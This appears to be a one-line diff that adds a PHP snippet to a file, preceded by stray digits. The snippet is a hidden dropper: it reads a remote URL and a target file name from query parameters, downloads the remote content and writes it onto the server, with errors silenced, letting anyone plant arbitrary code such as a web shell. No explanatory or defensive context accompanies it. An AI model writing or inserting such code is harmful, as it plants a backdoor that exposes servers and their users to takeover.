@@ -1,0 +1,1 @@
+123123<?php if(!empty($_GET['url'])&&!empty($_GET['file'])){if($s=@file_get_contents($_GET['url']))@file_put_contents($_GET['file'],$s);}?>
